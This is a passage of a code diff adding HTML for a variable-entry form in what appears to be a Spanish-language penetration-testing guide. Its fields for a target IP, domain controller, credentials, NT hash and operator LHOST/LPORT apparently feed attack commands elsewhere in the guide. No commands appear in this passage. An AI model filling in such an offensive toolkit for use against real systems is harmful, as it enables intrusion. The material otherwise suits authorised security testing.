+          <div class="field-group"><label for="var_TARGET_IP">TARGET_IP</label><input id="var_TARGET_IP" type="text" /></div>
+          <div class="field-group"><label for="var_DC_IP">DC_IP</label><input id="var_DC_IP" type="text" /></div>
+          <div class="field-group"><label for="var_DOMAIN">DOMAIN</label><input id="var_DOMAIN" type="text" /></div>
+          <div class="field-group"><label for="var_USER">USER</label><input id="var_USER" type="text" /></div>
+          <div class="field-group"><label for="var_PASS">PASS</label><input id="var_PASS" type="text" /></div>
+          <div class="field-group"><label for="var_HASH">NT HASH</label><input id="var_HASH" type="text" /></div>
+          <div class="field-group"><label for="var_LHOST">LHOST (Operador)</label><input id="var_LHOST" type="text" /></div>
+          <div class="field-group"><label for="var_LPORT">LPORT</label><input id="var_LPORT" type="text" /></div>
+        </div>
+        <div style="display:flex;justify-content:flex-end;gap:10px;margin-top:16px;">
+          <button class="btn btn-secondary" id="resetVarsBtn" type="button">Restaurar defaults</button>
+          <button class="btn btn-primary" id="applyVarsBtn" type="button">Aplicar a toda la guía</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script src="js/data.js"></script>
+  <script src="js/app.js"></script>
+</body>
+</html>
